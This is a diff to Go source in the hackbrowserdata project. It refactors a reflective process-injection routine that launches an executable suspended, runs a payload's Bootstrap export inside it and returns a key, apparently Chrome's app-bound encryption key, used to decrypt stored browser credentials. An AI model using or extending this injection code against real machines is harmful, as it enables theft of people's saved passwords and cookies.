@@ -18,19 +18,16 @@ import (
 	"github.com/moond4rk/hackbrowserdata/internal/winapi"
 )
 
-type Reflective struct {
-	WaitTimeout time.Duration
-}
-
 const (
 	exportName = "Bootstrap"
 	// 30s covers GoogleChromeElevationService cold-start on first call after boot.
-	defaultWait             = 30 * time.Second
+	injectWait              = 30 * time.Second
 	terminateWait           = 2 * time.Second
 	bootstrapParamFieldSize = 8
 )
 
-func (r *Reflective) Inject(exePath string, payload []byte, env map[string]string) ([]byte, error) {
+// Inject spawns exePath suspended, runs the payload's Bootstrap export in it, and returns the key it writes to scratch.
+func Inject(exePath string, payload []byte, env map[string]string) ([]byte, error) {
 	if len(payload) == 0 {
 		return nil, fmt.Errorf("injector: empty payload")
 	}
@@ -77,7 +74,7 @@ func (r *Reflective) Inject(exePath string, payload []byte, env map[string]strin
 		return nil, err
 	}
 
-	waitErr := runAndWait(pi.Process, payloadBase, loaderRVA, paramsBase, r.wait())
+	waitErr := runAndWait(pi.Process, payloadBase, loaderRVA, paramsBase, injectWait)
 	if waitErr != nil && !errors.Is(waitErr, errBootstrapTimeout) {
 		return nil, waitErr
 	}
@@ -101,10 +98,6 @@ func (r *Reflective) Inject(exePath string, payload []byte, env map[string]strin
 	if result.Status != bootstrap.KeyStatusReady {
 		return nil, fmt.Errorf("injector: payload did not publish key (%s)", formatABEError(result))
 	}
-	if len(result.Key) != bootstrap.KeyLen {
-		return nil, fmt.Errorf("injector: payload signaled ready but key length is %d (want %d)",
-			len(result.Key), bootstrap.KeyLen)
-	}
 	return result.Key, nil
 }
 
@@ -117,22 +110,15 @@ type scratchResult struct {
 	Key     []byte
 }
 
-func (r *Reflective) wait() time.Duration {
-	if r.WaitTimeout > 0 {
-		return r.WaitTimeout
-	}
-	return defaultWait
-}
-
 func validateAndLocateLoader(payload []byte) (uint32, error) {
-	arch, err := DetectPEArch(payload)
+	machine, err := detectPEArch(payload)
 	if err != nil {
 		return 0, fmt.Errorf("injector: detect payload arch: %w", err)
 	}
-	if arch != ArchAMD64 {
-		return 0, fmt.Errorf("injector: only amd64 payload is supported (got %s)", arch)
+	if machine != archAMD64 {
+		return 0, fmt.Errorf("injector: only amd64 payload is supported (got %s)", machine)
 	}
-	off, err := FindExportFileOffset(payload, exportName)
+	off, err := findExportFileOffset(payload, exportName)
 	if err != nil {
 		return 0, fmt.Errorf("injector: locate %s: %w", exportName, err)
 	}
